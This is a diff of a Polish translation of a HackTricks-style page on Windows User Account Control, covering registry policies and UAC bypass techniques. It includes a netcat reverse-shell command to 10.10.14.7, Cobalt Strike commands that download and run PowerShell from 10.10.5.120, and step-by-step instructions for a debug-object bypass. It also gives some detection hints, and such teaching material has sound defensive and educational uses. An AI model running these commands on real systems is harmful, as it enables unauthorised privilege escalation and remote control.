@@ -1,10 +1,10 @@
-# UAC - Kontrola konta użytkownika
+# <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC — Kontrola konta użytkownika
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## UAC
 
-[Kontrola konta użytkownika (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) to funkcja wyświetlająca **monit o zgodę na działania wymagające podwyższonych uprawnień**. Aplikacje mają różne poziomy `integrity`, a program z **wysokim poziomem** może wykonywać zadania, które **potencjalnie mogą narazić system na niebezpieczeństwo**. Gdy UAC jest włączone, aplikacje i zadania zawsze **działają w kontekście zabezpieczeń konta bez uprawnień administratora**, chyba że administrator jawnie zezwoli tym aplikacjom/zadaniom na dostęp do systemu na poziomie administratora. Jest to funkcja zwiększająca wygodę, która chroni administratorów przed niezamierzonymi zmianami, ale nie jest uznawana za granicę bezpieczeństwa.<sup>[[2]](#references)</sup>
+[Kontrola konta użytkownika (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) to funkcja, która wyświetla **monit o zgodę na wykonanie działań wymagających podwyższonych uprawnień**. Aplikacje mają różne poziomy `integrity`, a program o **wysokim poziomie** może wykonywać zadania, które **mogą potencjalnie naruszyć bezpieczeństwo systemu**. Gdy funkcja UAC jest włączona, aplikacje i zadania zawsze **działają w kontekście zabezpieczeń konta użytkownika bez uprawnień administratora** , chyba że administrator jawnie zezwoli tym aplikacjom lub zadaniom na uzyskanie dostępu do systemu na poziomie administratora. Jest to funkcja ułatwiająca pracę, która chroni administratorów przed niezamierzonymi zmianami, ale nie jest uznawana za granicę bezpieczeństwa.<sup>[[2]](#references)</sup>
 
 Więcej informacji o poziomach integralności:
 
@@ -13,49 +13,49 @@ Więcej informacji o poziomach integralności:
 ../windows-local-privilege-escalation/integrity-levels.md
 {{#endref}}
 
-Gdy UAC jest włączone, użytkownik będący administratorem otrzymuje 2 tokeny: token zwykłego użytkownika, który służy do wykonywania typowych działań przy średnim poziomie integralności, oraz token z uprawnieniami administratora.
+Gdy funkcja UAC jest włączona, użytkownikowi będącemu administratorem są przydzielane 2 tokeny: token standardowego użytkownika, służący do wykonywania zwykłych czynności przy średnim poziomie integralności, oraz token z uprawnieniami administratora.
 
-Ta [strona](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) szczegółowo opisuje działanie UAC, w tym proces logowania, sposób korzystania przez użytkownika oraz architekturę UAC.<sup>[[2]](#references)</sup> Administratorzy mogą używać zasad zabezpieczeń, aby konfigurować działanie UAC na potrzeby swojej organizacji lokalnie (za pomocą secpol.msc) albo konfigurować je i wdrażać za pomocą obiektów zasad grupy (GPO) w środowisku domeny Active Directory. Różne ustawienia omówiono szczegółowo [tutaj](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings). Dla UAC można ustawić 10 zasad grupy. Poniższa tabela zawiera dodatkowe informacje:
+Na tej [stronie](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) szczegółowo omówiono działanie funkcji UAC, w tym proces logowania i środowisko użytkownika, oraz architekturę UAC.<sup>[[2]](#references)</sup> Administratorzy mogą używać zasad zabezpieczeń, aby skonfigurować działanie funkcji UAC zgodnie z potrzebami swojej organizacji lokalnie (za pomocą secpol.msc), albo skonfigurować je i wdrożyć za pomocą obiektów zasad grupy (GPO) w środowisku domeny Active Directory. Poszczególne ustawienia szczegółowo omówiono [tutaj](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings). Dla funkcji UAC można ustawić 10 zasad grupy. Poniższa tabela zawiera więcej informacji:
 
 | Ustawienie zasad grupy                                                                                                                                                                                                                                                                                                                                                           | Klucz rejestru                | Ustawienie domyślne                                              |
 | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | --------------------------- | ------------------------------------------------------------ |
 | [Kontrola konta użytkownika: tryb zatwierdzania przez administratora dla wbudowanego konta Administrator](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-admin-approval-mode-for-the-built-in-administrator-account)                                                                                                           | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\FilterAdministratorToken`   | `0` (Wyłączone)                                             |
-| [Kontrola konta użytkownika: zachowanie monitu o podwyższenie uprawnień dla administratorów w trybie zatwierdzania przez administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (Monit o zgodę dla plików binarnych innych niż Windows na bezpiecznym pulpicie) |
-| [Kontrola konta użytkownika: zachowanie monitu o podwyższenie uprawnień dla zwykłych użytkowników](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (Monit o podanie poświadczeń na bezpiecznym pulpicie)         |
+| [Kontrola konta użytkownika: zachowanie monitu o podwyższenie uprawnień dla administratorów w trybie zatwierdzania przez administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (Monit o zgodę w przypadku plików binarnych innych niż Windows na bezpiecznym pulpicie) |
+| [Kontrola konta użytkownika: zachowanie monitu o podwyższenie uprawnień dla użytkowników standardowych](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (Monit o poświadczenia na bezpiecznym pulpicie)         |
 | [Kontrola konta użytkownika: wykrywanie instalacji aplikacji i monit o podwyższenie uprawnień](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-detect-application-installations-and-prompt-for-elevation)                                                                                                 | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableInstallerDetection`   | `1` (Włączone; domyślnie wyłączone w wersji Enterprise)           |
-| [Kontrola konta użytkownika: podwyższanie uprawnień tylko dla podpisanych i zweryfikowanych plików wykonywalnych](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0` (Wyłączone)                                             |
-| [Kontrola konta użytkownika: podwyższanie uprawnień dla aplikacji UIAccess zainstalowanych tylko w bezpiecznych lokalizacjach](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1` (Włączone)                                              |
-| [Kontrola konta użytkownika: uruchamianie wszystkich administratorów w trybie zatwierdzania przez administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1` (Włączone)                                              |
-| [Kontrola konta użytkownika: zezwalanie aplikacjom UIAccess na wyświetlanie monitów o podwyższenie uprawnień bez używania bezpiecznego pulpitu](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0` (Wyłączone)                                             |
-| [Kontrola konta użytkownika: przełączanie na bezpieczny pulpit podczas wyświetlania monitu o podwyższenie uprawnień](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1` (Włączone)                                              |
-| [Kontrola konta użytkownika: wirtualizacja nieudanych zapisów plików i rejestru do lokalizacji użytkownika](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1` (Włączone)                                              |
+| [Kontrola konta użytkownika: podwyższaj uprawnienia tylko plików wykonywalnych z podpisem i zweryfikowanych](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0` (Wyłączone)                                             |
+| [Kontrola konta użytkownika: podwyższaj uprawnienia tylko aplikacji UIAccess zainstalowanych w bezpiecznych lokalizacjach](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1` (Włączone)                                              |
+| [Kontrola konta użytkownika: uruchamiaj wszystkich administratorów w trybie zatwierdzania przez administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1` (Włączone)                                              |
+| [Kontrola konta użytkownika: zezwalaj aplikacjom UIAccess na żądanie podwyższenia uprawnień bez używania bezpiecznego pulpitu](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0` (Wyłączone)                                             |
+| [Kontrola konta użytkownika: przełączaj na bezpieczny pulpit podczas żądania podwyższenia uprawnień](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1` (Włączone)                                              |
+| [Kontrola konta użytkownika: wirtualizuj nieudane zapisy plików i rejestru w lokalizacjach poszczególnych użytkowników](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1` (Włączone)                                              |
 
-### Zasady instalowania oprogramowania w systemie Windows
+### <span class="translation-source-anchor" id="policies-for-installing-software-on-windows"></span>Zasady instalowania oprogramowania w systemie Windows
 
-**Lokalne zasady zabezpieczeń** (w większości systemów dostępne przez „secpol.msc”) są domyślnie skonfigurowane tak, aby **uniemożliwiać użytkownikom bez uprawnień administratora instalowanie oprogramowania**. Oznacza to, że nawet jeśli użytkownik bez uprawnień administratora może pobrać instalator oprogramowania, nie będzie mógł go uruchomić bez konta administratora.
+**Lokalne zasady zabezpieczeń** (w większości systemów „secpol.msc”) są domyślnie skonfigurowane tak, aby **uniemożliwiać użytkownikom bez uprawnień administratora instalowanie oprogramowania**. Oznacza to, że nawet jeśli użytkownik bez uprawnień administratora może pobrać instalator oprogramowania, nie będzie mógł go uruchomić bez konta administratora.
 
-### Klucze rejestru wymuszające monit UAC o podwyższenie uprawnień
+### <span class="translation-source-anchor" id="registry-keys-to-force-uac-to-ask-for-elevation"></span>Klucze rejestru wymuszające żądanie podwyższenia uprawnień przez UAC
 
-Jako zwykły użytkownik bez uprawnień administratora możesz sprawić, że konto „zwykłego” użytkownika będzie **proszone przez UAC o podanie poświadczeń**, gdy podejmie próbę wykonania określonych działań. Wymaga to zmiany niektórych **kluczy rejestru**, do czego potrzebne są uprawnienia administratora, chyba że istnieje **UAC bypass** lub atakujący jest już zalogowany jako administrator.
+Jako użytkownik standardowy bez uprawnień administratora możesz dopilnować, aby konto „standardowe” **było proszone przez UAC o podanie poświadczeń** podczas próby wykonania określonych czynności. Wymagałoby to zmodyfikowania określonych **kluczy rejestru**, do czego potrzebne są uprawnienia administratora, chyba że istnieje **obejście UAC** albo atakujący jest już zalogowany jako administrator.
 
-Nawet jeśli użytkownik należy do grupy **Administrators**, te zmiany wymuszają **ponowne podanie poświadczeń konta** w celu wykonania działań administracyjnych.
+Nawet jeśli użytkownik należy do grupy **Administratorzy** , te zmiany wymuszają **ponowne podanie poświadczeń konta** w celu wykonania czynności administracyjnych.
 
-**W praktyce jest to przydatne tylko wtedy, gdy masz już token z podwyższonymi uprawnieniami, UAC bypass albo błędną konfigurację pozwalającą na zmianę tych kluczy; w przeciwnym razie zapis w rejestrze zostanie zablokowany.**
+**W praktyce jest to przydatne tylko wtedy, gdy masz już token z podwyższonymi uprawnieniami, możesz obejść UAC albo istnieje błędna konfiguracja umożliwiająca zmianę tych kluczy; w przeciwnym razie zapis do rejestru zostanie zablokowany.**
 
-Należy zmienić następujące klucze i wpisy rejestru (wartości domyślne podano w nawiasach):
+Klucze i wpisy rejestru, które należy zmienić, są następujące (w nawiasach podano ich wartości domyślne):
 
 - `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System`:
   - `ConsentPromptBehaviorUser` = 1 (3)
   - `ConsentPromptBehaviorAdmin` = 1 (5)
   - `PromptOnSecureDesktop` = 1 (1)
 
-Można to również zrobić ręcznie za pomocą narzędzia Lokalne zasady zabezpieczeń. Po wprowadzeniu zmian operacje administracyjne będą powodować monit o ponowne podanie poświadczeń.
+Można to również zrobić ręcznie za pomocą narzędzia Lokalne zasady zabezpieczeń. Po wprowadzeniu zmian wykonanie operacji administracyjnych powoduje wyświetlenie monitu o ponowne podanie poświadczeń.
 
-### Uwaga
+### <span class="translation-source-anchor" id="note"></span>Uwaga
 
-**Kontrola konta użytkownika nie jest granicą bezpieczeństwa.** Dlatego zwykli użytkownicy nie mogą wydostać się ze swoich kont i uzyskać uprawnień administratora bez wykorzystania exploita do eskalacji uprawnień lokalnych.
+**Kontrola konta użytkownika nie jest granicą zabezpieczeń.** Dlatego użytkownicy standardowi nie mogą opuścić swoich kont i uzyskać uprawnień administratora bez wykorzystania luki umożliwiającej lokalne podniesienie uprawnień.
 
-### Poproś użytkownika o „pełny dostęp do komputera”
+### <span class="translation-source-anchor" id="ask-for-full-computer-access-to-a-user"></span>Poproś użytkownika o „pełny dostęp do komputera”
 
 ```powershell
 hostname | Set-Clipboard
@@ -66,36 +66,36 @@ New-PSSession -Name "Case ID: 1527846" -ComputerName hostname
 Enter-PSSession -ComputerName hostname
 ```
 
-### Uprawnienia UAC
+### <span class="translation-source-anchor" id="uac-privileges"></span>Uprawnienia UAC
 
-- Internet Explorer Protected Mode używa kontroli integralności, aby uniemożliwić procesom o wysokim poziomie integralności (takim jak przeglądarki internetowe) dostęp do danych o niskim poziomie integralności (takich jak folder tymczasowych plików internetowych). Osiąga się to przez uruchomienie przeglądarki z tokenem o niskim poziomie integralności. Gdy przeglądarka próbuje uzyskać dostęp do danych przechowywanych w strefie o niskim poziomie integralności, system operacyjny sprawdza poziom integralności procesu i odpowiednio zezwala na dostęp. Ta funkcja pomaga zapobiegać uzyskiwaniu przez ataki zdalnego wykonania kodu dostępu do poufnych danych w systemie.
-- Gdy użytkownik loguje się do systemu Windows, system tworzy token dostępu zawierający listę uprawnień użytkownika. Uprawnienia są definiowane jako połączenie praw i możliwości użytkownika. Token zawiera również listę poświadczeń użytkownika, czyli danych używanych do uwierzytelniania go na komputerze i uzyskiwania dostępu do zasobów w sieci.
+- Tryb chroniony programu Internet Explorer używa kontroli integralności, aby uniemożliwić procesom o wysokim poziomie integralności (takim jak przeglądarki internetowe) dostęp do danych o niskim poziomie integralności (takich jak folder tymczasowych plików internetowych). Osiąga się to, uruchamiając przeglądarkę z tokenem o niskim poziomie integralności. Gdy przeglądarka próbuje uzyskać dostęp do danych przechowywanych w strefie o niskim poziomie integralności, system operacyjny sprawdza poziom integralności procesu i odpowiednio zezwala na dostęp. Ta funkcja pomaga zapobiegać uzyskiwaniu przez ataki zdalnego wykonania kodu dostępu do poufnych danych w systemie.
+- Gdy użytkownik loguje się w systemie Windows, system tworzy token dostępu zawierający listę uprawnień użytkownika. Uprawnienia definiuje się jako połączenie praw i możliwości użytkownika. Token zawiera również listę poświadczeń użytkownika, które służą do uwierzytelniania go na komputerze oraz w zasobach sieciowych.
 
-### Autoadminlogon
+### <span class="translation-source-anchor" id="autoadminlogon"></span>Automatyczne logowanie administratora
 
-Aby skonfigurować automatyczne logowanie określonego użytkownika do systemu Windows podczas uruchamiania, ustaw **klucz rejestru `AutoAdminLogon`**. Jest to przydatne w środowiskach kiosków lub do celów testowych. Używaj tej funkcji tylko w zabezpieczonych systemach, ponieważ powoduje ona ujawnienie hasła w rejestrze.
+Aby skonfigurować system Windows tak, by podczas uruchamiania automatycznie logował określonego użytkownika, ustaw **klucz rejestru `AutoAdminLogon`**. Jest to przydatne w środowiskach z kioskami lub do celów testowych. Używaj tej funkcji tylko w zabezpieczonych systemach, ponieważ hasło jest widoczne w rejestrze.
 
-Ustaw następujące klucze za pomocą Edytora rejestru lub polecenia `reg add`:
+Ustaw poniższe klucze za pomocą Edytora rejestru lub polecenia `reg add`:
 
 - `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon`:
   - `AutoAdminLogon` = 1
-  - `DefaultUsername` = username
-  - `DefaultPassword` = password
+  - `DefaultUsername` = nazwa użytkownika
+  - `DefaultPassword` = hasło
 
-Aby przywrócić normalne zachowanie logowania, ustaw `AutoAdminLogon` na 0.
+Aby przywrócić normalne logowanie, ustaw `AutoAdminLogon` na 0.
 
-## UAC bypass
+## <span class="translation-source-anchor" id="uac-bypass"></span>Obejście UAC
 
 > [!TIP]
-> Pamiętaj, że jeśli masz dostęp graficzny do komputera ofiary, UAC bypass jest prosty — wystarczy kliknąć „Tak”, gdy pojawi się monit UAC.
+> Pamiętaj, że jeśli masz graficzny dostęp do komputera ofiary, obejście UAC jest proste — gdy pojawi się monit UAC, wystarczy kliknąć „Tak”.
 
-UAC bypass jest potrzebny w następującej sytuacji: **UAC jest aktywne, Twój proces działa w kontekście o średnim poziomie integralności, a Twoje konto należy do grupy administratorów**.
+Obejście UAC jest potrzebne w następującej sytuacji: **UAC jest włączone, proces działa w kontekście o średnim poziomie integralności, a użytkownik należy do grupy administratorów**.
 
-Warto wspomnieć, że **znacznie trudniej jest przeprowadzić UAC bypass, gdy poziom zabezpieczeń jest najwyższy (Always), niż gdy ustawiony jest którykolwiek z pozostałych poziomów (Default).**
+Należy pamiętać, że **obejście UAC jest znacznie trudniejsze, gdy ustawiono najwyższy poziom zabezpieczeń (Zawsze powiadamiaj), niż gdy ustawiono dowolny z pozostałych poziomów (Domyślny).**
 
-### Szybka ocena sytuacji z powłoki o średnim poziomie integralności
+### <span class="translation-source-anchor" id="fast-triage-from-a-medium-integrity-shell"></span>Szybka analiza z powłoki o średnim poziomie integralności
 
-Zanim spróbujesz przeprowadzić bypass, upewnij się, że znajdujesz się w odpowiedniej sytuacji, i sprawdź kompilację systemu pod kątem znanych, działających metod:
+Zanim spróbujesz obejścia, upewnij się, że sytuacja jest odpowiednia, i dopasuj kompilację systemu do znanych działających metod:
 
 ```powershell
 whoami /groups
@@ -107,13 +107,13 @@ schtasks /Query /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 ```
 
 Praktyczne uwagi:
-- Jeśli `EnableLUA=0`, nie potrzebujesz bypassu: każdy token administratora może bezpośrednio zażądać wysokiego poziomu integralności.
-- `ConsentPromptBehaviorAdmin=2` lub `5` to typowy scenariusz dla bypassów auto-elevate / opartych na COM.
-- `Always Notify` podnosi poprzeczkę, ale i tak przetestuj konkretną kompilację, zamiast zakładać, że próba się nie powiedzie: UACME nadal śledzi niektóre metody zgodne z `AlwaysNotify` na współczesnych kompilacjach Windows.<sup>[[3]](#references)</sup>
+- Jeśli `EnableLUA=0`, obejście nie jest potrzebne: każdy token administratora może bezpośrednio zażądać wysokiego poziomu integralności.
+- `ConsentPromptBehaviorAdmin=2` lub `5` to typowy scenariusz dla metod automatycznego podwyższania uprawnień lub obejść opartych na COM.
+- Ustawienie `Always Notify` podnosi poprzeczkę, ale nadal należy przetestować konkretną kompilację, zamiast zakładać, że próba się nie powiedzie: UACME nadal śledzi niektóre metody zgodne z ustawieniem `AlwaysNotify compatible` w nowoczesnych kompilacjach systemu Windows.<sup>[[3]](#references)</sup>
 
-### UAC wyłączone
+### <span class="translation-source-anchor" id="uac-disabled"></span>UAC wyłączone
 
-Jeśli UAC jest już wyłączone (`ConsentPromptBehaviorAdmin` ma wartość **`0`**), możesz **uruchomić reverse shell z uprawnieniami administratora** (wysoki poziom integralności), używając czegoś takiego:
+Jeśli funkcja UAC jest już wyłączona (`ConsentPromptBehaviorAdmin` ma wartość **`0`**), możesz **uruchomić powłokę zwrotną z uprawnieniami administratora** (wysoki poziom integralności), używając na przykład:
 
 ```bash
 #Put your reverse shell instead of "calc.exe"
@@ -121,31 +121,31 @@ Start-Process powershell -Verb runAs "calc.exe"
 Start-Process powershell -Verb runAs "C:\Windows\Temp\nc.exe -e powershell 10.10.14.7 4444"
 ```
 
-#### UAC bypass przez duplikację tokenu
+#### <span class="translation-source-anchor" id="uac-bypass-with-token-duplication"></span>Obejście UAC przez duplikację tokenu
 
 - [https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/](https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/)
 - [https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html](https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html)
 
-### Local RPC + wielokrotnego użytku obiekt debugowania
+### <span class="translation-source-anchor" id="local-rpc--reusable-debug-object"></span>Lokalne RPC + ponownie używany obiekt debugowania
 
-Interfejs local RPC AppInfo `201ef99a-7fa0-444c-9399-19ba84f12a1a` może utworzyć proces z włączonym debugowaniem. Procesy utworzone w trybie debugowania na tym samym wątku współdzielą jego obiekt debugowania; zdarzenie debugowania utworzenia procesu zawiera uchwyt do procesu z pełnym dostępem, nawet jeśli sam wynik RPC przyznaje tylko ograniczony dostęp. Dzięki temu ponowne użycie obiektu debugowania staje się prymitywem UAC dla użytkownika o średnim poziomie integralności, należącego do grupy Administrators.<sup>[[11]](#references)[[12]](#references)</sup>
+Interfejs lokalnego RPC AppInfo `201ef99a-7fa0-444c-9399-19ba84f12a1a` może utworzyć proces z włączonym debugowaniem. Procesy utworzone w trybie debugowania na tym samym wątku współdzielą jego obiekt debugowania; zdarzenie debugowania związane z utworzeniem procesu zawiera uchwyt procesu z pełnym dostępem, nawet jeśli wynik RPC zapewnia jedynie ograniczony dostęp. Dzięki temu ponowne użycie obiektu debugowania staje się techniką obejścia UAC dla użytkownika o średnim poziomie integralności należącego do grupy Administratorzy.<sup>[[11]](#references)[[12]](#references)</sup>
 
-Praktyczny łańcuch wygląda następująco:<sup>[[11]](#references)[[12]](#references)</sup>
+Praktyczny łańcuch działań wygląda następująco:<sup>[[11]](#references)[[12]](#references)</sup>
 
-1. Wywołaj metodę local RPC (bezpośrednio lub przez `NdrAsyncClientCall`), aby utworzyć niewyewoluowany proces ofiarny z włączonym debugowaniem.
-2. Odpytaj `ProcessDebugObjectHandle` za pomocą `NtQueryInformationProcess`, odłącz obiekt przez `NtRemoveProcessDebug`, zachowaj go i zakończ proces ofiarny.
-3. Użyj tego samego interfejsu RPC, aby utworzyć zaufany, automatycznie podwyższający uprawnienia proces, a następnie powiąż zapisany obiekt z wywołującym wątkiem przez `DbgUiSetThreadDebugObject`.
-4. Wywołaj `WaitForDebugEvent` i pobierz uchwyt procesu ze zdarzenia `CREATE_PROCESS_DEBUG_EVENT`; przed wznowieniem procesu zduplikuj go za pomocą `NtDuplicateObject`.
-5. Przekaż zduplikowany uchwyt do `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` i uruchom payload ze strukturą rozszerzonych informacji startowych. W ten sposób ponownie wykorzystujesz kontekst podwyższonych uprawnień procesu i nadajesz procesowi potomnemu wiarygodnie wyglądającą relację z procesem nadrzędnym.
+1. Wywołaj metodę lokalnego RPC (bezpośrednio lub przez `NdrAsyncClientCall`), aby utworzyć niepodniesiony proces ofiarny z włączonym debugowaniem.
+2. Pobierz `ProcessDebugObjectHandle` za pomocą `NtQueryInformationProcess`, odłącz go przy użyciu `NtRemoveProcessDebug`, zachowaj obiekt i zakończ proces ofiarny.
+3. Użyj tego samego interfejsu RPC, aby utworzyć zaufany, automatycznie podnoszony proces, a następnie powiąż zapisany obiekt z wywołującym wątkiem za pomocą `DbgUiSetThreadDebugObject`.
+4. Wywołaj `WaitForDebugEvent` i pobierz uchwyt procesu ze zdarzenia `CREATE_PROCESS_DEBUG_EVENT`; zduplikuj go za pomocą `NtDuplicateObject`, zanim wznowisz działanie.
+5. Przekaż zduplikowany uchwyt do `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` i uruchom ładunek, używając rozszerzonej struktury informacji startowych. Pozwala to zarówno ponownie wykorzystać kontekst podniesionego procesu, jak i zapewnić procesowi potomnemu wiarygodnie wyglądającą relację z procesem nadrzędnym.
 
-Szukaj krótkiej sekwencji zdarzeń, a nie tylko automatycznie podwyższającego uprawnienia pliku binarnego: tworzenia procesu przez local AppInfo RPC, zapytań `ProcessDebugObjectHandle`, odłączania i ponownego dołączania debuggera, natychmiastowego zdarzenia debugowania utworzenia procesu, duplikowania uchwytu oraz procesu potomnego, którego zarejestrowany proces nadrzędny nie jest tym, który wywołał API tworzące proces.<sup>[[12]](#references)</sup>
+Szukaj krótkiej sekwencji, a nie tylko automatycznie podnoszonego pliku binarnego: tworzenie procesu przez lokalne RPC AppInfo, zapytania o `ProcessDebugObjectHandle`, odłączanie i ponowne dołączanie debugera, natychmiastowe zdarzenie debugowania utworzenia procesu, duplikowanie uchwytu, oraz procesu potomnego, którego zarejestrowany proces nadrzędny nie odpowiada procesowi, który wykonał funkcje tworzące.<sup>[[12]](#references)</sup>
 
-### **Bardzo** podstawowy „bypass” UAC (pełny dostęp do systemu plików)
+### <span class="translation-source-anchor" id="very-basic-uac-bypass-full-file-system-access"></span>**Bardzo** podstawowe „obejście” UAC (pełny dostęp do systemu plików)
 
-Jeśli masz shell użytkownika należącego do grupy Administrators, możesz **zamontować udział C$** przez SMB (system plików) lokalnie jako nowy dysk i uzyskasz **dostęp do całego systemu plików** (nawet do folderu domowego Administratora).
+Jeśli masz powłokę użytkownika należącego do grupy Administratorzy, możesz **zamontować udział C$** przez SMB (system plików) lokalnie jako nowy dysk, uzyskując **dostęp do całej zawartości systemu plików** (nawet do folderu domowego administratora).
 
 > [!WARNING]
-> **Wygląda na to, że ten trik już nie działa**
+> **Wygląda na to, że ta sztuczka już nie działa**
 
 ```bash
 net use Z: \\127.0.0.1\c$
@@ -155,9 +155,9 @@ cd C$
 dir \\127.0.0.1\c$\Users\Administrator\Desktop
 ```
 
-### Obejście UAC za pomocą Cobalt Strike
+### <span class="translation-source-anchor" id="uac-bypass-with-cobalt-strike"></span>Obejście UAC za pomocą Cobalt Strike
 
-Techniki Cobalt Strike będą działać tylko wtedy, gdy poziom zabezpieczeń UAC nie jest ustawiony na maksimum.
+Techniki Cobalt Strike działają tylko wtedy, gdy UAC nie jest ustawione na maksymalny poziom zabezpieczeń
 
 ```bash
 # UAC bypass via token duplication
@@ -171,27 +171,27 @@ runasadmin uac-token-duplication powershell.exe -nop -w hidden -c "IEX ((new-obj
 runasadmin uac-cmstplua powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://10.10.5.120:80/b'))"
 ```
 
-**Empire** i **Metasploit** mają również kilka modułów do **omijania** **UAC**.
+**Empire** i **Metasploit** również zawierają kilka modułów do **obchodzenia** **UAC**.
 
-### Podwyższone uprawnieniami interfejsy COM (`ICMLuaUtil` / `CMSTPLUA`)
